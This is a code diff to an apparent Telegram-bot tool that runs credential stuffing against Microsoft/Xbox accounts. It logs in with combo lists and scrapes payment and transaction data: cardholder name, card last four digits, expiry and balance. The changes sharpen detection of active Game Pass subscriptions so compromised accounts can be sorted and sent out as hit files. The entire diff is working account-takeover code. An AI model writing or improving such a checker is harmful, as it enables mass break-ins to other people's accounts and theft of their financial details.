@@ -48,14 +48,12 @@ BASE_COOKIES = {
     "MSFPC": "GUID=09547181a6984b52ad37278edb4b6ee6&HASH=0954&LV=202405&V=4&LU=1714868413949",
 }
 
-GAMEPASS_KEYWORDS = (
-    "game pass",
-    "gamepass",
+ACTIVE_GAMEPASS_KEYWORDS = (
+    "game pass ultimate",
     "pc game pass",
     "xbox game pass",
-    "game pass ultimate",
-    "xbox live gold",
-    "ea play",
+    "game pass",
+    "gamepass",
 )
 
 
@@ -100,12 +98,49 @@ def parse_combos_from_text(content: str):
     return combos
 
 
-def has_gamepass_subscription(capture_data: str, pay_source: str, trans_source: str) -> bool:
-    combined = f"{capture_data or ''} {pay_source or ''} {trans_source or ''}".lower()
-    return any(kw in combined for kw in GAMEPASS_KEYWORDS)
+def extract_active_subscription_title(trans_source: str) -> str:
+    try:
+        trans_json = json.loads(trans_source) if trans_source else {}
+        transactions = trans_json if isinstance(trans_json, list) else safe_get(trans_json, ["value"], [])
+        if isinstance(transactions, list):
+            for tx in transactions:
+                if not isinstance(tx, dict):
+                    continue
+                status = str(safe_get(tx, ["status"]) or safe_get(tx, ["state"]) or "").lower()
+                title = (
+                    safe_get(tx, ["title"])
+                    or safe_get(tx, ["productTitle"])
+                    or safe_get(tx, ["name"])
+                    or ""
+                )
+                title_str = str(title).strip()
+                title_lower = title_str.lower()
+                if any(kw in title_lower for kw in ACTIVE_GAMEPASS_KEYWORDS):
+                    if any(bad in status for bad in ("cancel", "refund", "failed", "expired", "declined")):
+                        continue
+                    return title_str
+    except Exception as e:
+        log_msg("SUB_PARSE", "transactions", str(e))
+    return ""
 
 
-def parse_all_captures(pay_source: str, trans_source: str) -> str:
+def has_gamepass_subscription(sub_title: str, capture_data: str) -> bool:
+    sub_lower = (sub_title or "").strip().lower()
+    if sub_lower and sub_lower != "none":
+        if any(kw in sub_lower for kw in ACTIVE_GAMEPASS_KEYWORDS):
+            return True
+
+    sub_match = re.search(r"\[Sub:\s*([^\|\]]+)\]", capture_data or "", flags=re.IGNORECASE)
+    if sub_match:
+        parsed_sub = sub_match.group(1).strip().lower()
+        if parsed_sub and parsed_sub != "none":
+            if any(kw in parsed_sub for kw in ACTIVE_GAMEPASS_KEYWORDS):
+                return True
+
+    return False
+
+
+def parse_all_captures(pay_source: str, trans_source: str):
     try:
         pay_json = json.loads(pay_source) if pay_source else {}
         trans_json = json.loads(trans_source) if trans_source else {}
@@ -149,7 +184,13 @@ def parse_all_captures(pay_source: str, trans_source: str) -> str:
 
         balance = safe_get(first_tx, ["balance"], "0.00")
         currency = safe_get(first_tx, ["currency"]) or safe_get(first_tx, ["totalAmountCurrency"]) or "USD"
-        subscription = safe_get(first_tx, ["title"]) or safe_get(first_tx, ["productTitle"]) or "None"
+        active_sub = extract_active_subscription_title(trans_source)
+        subscription = (
+            active_sub
+            or safe_get(first_tx, ["title"])
+            or safe_get(first_tx, ["productTitle"])
+            or "None"
+        )
         quantity = safe_get(first_tx, ["quantity"], "1")
         price = safe_get(first_tx, ["totalAmount"], "0.00")
 
@@ -168,10 +209,11 @@ def parse_all_captures(pay_source: str, trans_source: str) -> str:
 
         card_info = f"[CardHolder: {fullname} | CC Last4: {last4} | Exp: {exp_m}/{exp_y} | Type: {card_type}]"
         wallet_info = f"[Balance: {balance} {currency} | Sub: {subscription} | Price: {price} {currency} | Qty: {quantity}]"
-        return f"{wallet_info} | {card_info} | Country: {country}"
+        capture_str = f"{wallet_info} | {card_info} | Country: {country}"
+        return capture_str, str(subscription)
     except Exception as e:
         log_msg("PARSE_EXC", "capture", str(e))
-        return "Parsed with errors"
+        return "Parsed with errors", "None"
 
 
 def check_single_account(username: str, password: str):
@@ -282,8 +324,8 @@ def check_single_account(username: str, password: str):
         pay_resp = session.get(pay_url, headers=pay_headers, timeout=TIMEOUT, verify=False)
         trans_resp = session.get(trans_url, headers=pay_headers, timeout=TIMEOUT, verify=False)
 
-        capture_data = parse_all_captures(pay_resp.text, trans_resp.text)
-        is_gp = has_gamepass_subscription(capture_data, pay_resp.text, trans_resp.text)
+        capture_data, sub_title = parse_all_captures(pay_resp.text, trans_resp.text)
+        is_gp = has_gamepass_subscription(sub_title, capture_data)
         return ("HIT", {"capture": capture_data, "gamepass": is_gp})
 
     except Exception as e:
@@ -433,7 +475,7 @@ def run_scan_job(chat_id: int, combos, reply_to_msg_id=None):
         f"━━━━━━━━━━━━━━━━━━━\n"
         f"💎 Hits: {stats['hits']}\n"
         f"🎮 Game Pass: {len(gamepass_lines)}\n"
-        f"🕹️ العاب فقط: {len(games_only_lines)}\n"
+        f"🕹️ Games Only: {len(games_only_lines)}\n"
         f"❌ Bad: {stats['bad']}\n"
         f"🔒 2FA: {stats['two_fa']}\n"
         f"⚠️ Errors: {stats['errors']}\n"
@@ -447,13 +489,13 @@ def run_scan_job(chat_id: int, combos, reply_to_msg_id=None):
         chat_id,
         f"gamepass_hits_{chat_id}.txt",
         gamepass_lines,
-        "📁 ملف حسابات كيم باص نشط",
+        "Game Pass",
     )
     send_temp_document(
         chat_id,
         f"games_only_hits_{chat_id}.txt",
         games_only_lines,
-        "📁 ملف العاب فقط",
+        "Games Only",
     )
 
 
